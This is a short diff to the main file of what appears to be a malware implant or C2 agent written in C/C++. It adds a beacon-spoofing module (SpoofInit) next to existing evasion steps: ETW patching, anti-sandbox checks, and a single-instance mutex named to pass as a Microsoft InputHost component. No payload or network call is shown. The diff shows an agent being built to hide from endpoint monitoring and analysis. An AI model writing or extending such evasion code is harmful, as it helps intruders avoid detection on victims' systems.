@@ -4,6 +4,7 @@
 #include "api_resolver/resolver.h"
 #include "evasion/patching/etw_patching.h"
 #include "evasion/anti-sandbox/antisandbox.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 static bool AlreadyRunning() {
     HANDLE h = CreateMutexW(nullptr, FALSE, L"Local\\Microsoft\\InputHost_Mtx");
@@ -16,6 +17,7 @@ int main() {
     if (AlreadyRunning()) return 0;
 
     etwpatching();
+    SpoofInit();
     AgentConfig cfg  = GetAgentConfig();
     TargetInfo  info = {};
 
